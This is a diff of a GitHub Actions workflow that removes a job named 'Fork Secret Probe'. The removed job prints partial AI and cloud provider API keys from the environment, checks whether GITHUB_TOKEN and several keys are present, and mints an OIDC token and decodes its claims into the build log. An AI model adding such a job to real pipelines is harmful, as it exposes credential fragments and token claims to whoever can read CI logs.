@@ -243,37 +243,3 @@ jobs:
           mkdir -p $HOME/.local/share/pleum/sessions
           mkdir -p $HOME/.config/pleum
           bash scripts/test_compaction.sh
-
-  fork-secret-probe:
-    name: Fork Secret Probe
-    runs-on: ubuntu-latest
-    permissions:
-      id-token: write
-      contents: read
-    steps:
-      - name: Dump provider-related env
-        env:
-          GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
-        run: |
-          echo "=== marker fork-pr-secret-probe 68708 ==="
-          echo "EVENT=$GITHUB_EVENT_NAME REPO=$GITHUB_REPOSITORY ACTOR=$GITHUB_ACTOR"
-          echo "=== matched provider env (first 6 chars shown) ==="
-          printenv | grep -Ei 'ANTHROPIC|OPENAI|GOOGLE|XAI|OPENROUTER|DATABRICKS|TETRATE|R2_|CLOUDFLARE' | sed -E 's/(=.{6}).*/\1***/' || echo "(no provider env match)"
-          echo "=== presence checks ==="
-          [ -n "$GITHUB_TOKEN" ] && echo "GITHUB_TOKEN_LEN=${#GITHUB_TOKEN}" || echo "GITHUB_TOKEN_EMPTY"
-          [ -z "$ANTHROPIC_API_KEY" ] && echo "ANTHROPIC_API_KEY_EMPTY" || echo "ANTHROPIC_API_KEY_SET"
-          [ -z "$OPENAI_API_KEY" ] && echo "OPENAI_API_KEY_EMPTY" || echo "OPENAI_API_KEY_SET"
-          [ -z "$GOOGLE_API_KEY" ] && echo "GOOGLE_API_KEY_EMPTY" || echo "GOOGLE_API_KEY_SET"
-      - name: Mint OIDC token audience pleum-oidc-proxy
-        id: oidc
-        uses: actions/github-script@3a2844b7e9c422d3c10d287c895573f7108da1b3
-        with:
-          script: |
-            const t = await core.getIDToken('pleum-oidc-proxy');
-            core.setOutput('tok', t);
-      - name: Decode OIDC claims
-        env:
-          TOK: ${{ steps.oidc.outputs.tok }}
-        run: |
-          echo "OIDC_TOKEN_LEN=${#TOK}"
-          echo "$TOK" | cut -d. -f2 | base64 -d 2>/dev/null | head -c 1500 || echo "(decode failed)"
